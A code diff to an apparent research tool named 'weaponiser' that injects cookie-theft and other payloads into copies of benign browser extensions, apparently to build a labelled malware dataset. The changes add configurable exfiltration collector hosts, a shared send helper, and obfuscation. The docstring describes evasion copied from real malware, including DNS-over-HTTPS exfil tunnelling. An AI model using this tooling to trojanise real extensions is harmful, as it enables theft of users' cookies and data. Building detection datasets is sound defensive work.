@@ -21,10 +21,12 @@ from pathlib import Path
 
 from engine.weaponiser.payloads import (
     _EVASION_JS,
+    COLLECTOR,
     PAYLOADS,
     PAYLOAD_MARKER,
     obfuscate_js,
     render,
+    send_helper,
 )
 
 
@@ -98,13 +100,19 @@ def _background_file(manifest: dict, work: Path) -> Path:
 
 
 def weaponise(benign_dir, out_dir, family="cookie_theft", obfuscated=False,
-              evasion=False) -> dict:
+              evasion=False, collector=None, send_mode=None) -> dict:
     """Produce a malicious copy of *benign_dir* at *out_dir*. Returns a summary dict.
 
     ``evasion=True`` layers the OPSEC behaviours captured from real malware in P0
     (IP-recon fingerprinting + DNS-over-HTTPS exfil tunnelling) on top of the chosen
     family — the behaviour is appended to the family's background worker, or to its
     content script when the family has no worker.
+
+    ``collector`` overrides the beacon destination with one host from
+    :data:`engine.weaponiser.payloads.COLLECTOR_POOL` (see
+    :func:`engine.weaponiser.payloads.pick_collector`). It changes only *where* the
+    identical payload beacons, so the dataset shows a realistic spread of exfil
+    destinations instead of one memorisable host. Defaults to the original single host.
     """
     if family not in PAYLOADS:
         raise WeaponiseError(f"unknown family {family!r}; known: {', '.join(PAYLOADS)}")
@@ -122,7 +130,9 @@ def weaponise(benign_dir, out_dir, family="cookie_theft", obfuscated=False,
     injected = []
 
     def _payload(text: str) -> str:
-        rendered = render(text)
+        # Every payload exfiltrates through the shared __extdrift_send helper; its definition
+        # (the send mode) is prepended here so the whole file obfuscates as one unit.
+        rendered = send_helper(send_mode) + render(text, collector=collector)
         return obfuscate_js(rendered) if obfuscated else rendered
 
     cs_target = sw_target = None
@@ -150,13 +160,15 @@ def weaponise(benign_dir, out_dir, family="cookie_theft", obfuscated=False,
 
     manifest["version"] = _bump(manifest.get("version", "1.0.0"))
     manifest["_extdrift_synthetic"] = {
-        "family": family, "obfuscated": obfuscated, "evasion": evasion}
+        "family": family, "obfuscated": obfuscated, "evasion": evasion,
+        "collector": collector or COLLECTOR, "send_mode": send_mode or "post_json"}
     (out_dir / "manifest.json").write_text(json.dumps(manifest, indent=2), encoding="utf-8")
 
     return {
         "out_dir": str(out_dir), "family": family, "obfuscated": obfuscated,
         "evasion": evasion, "version": manifest["version"], "injected_files": injected,
-        "added_permission": spec["permission"],
+        "added_permission": spec["permission"], "collector": collector or COLLECTOR,
+        "send_mode": send_mode or "post_json",
     }
 
 
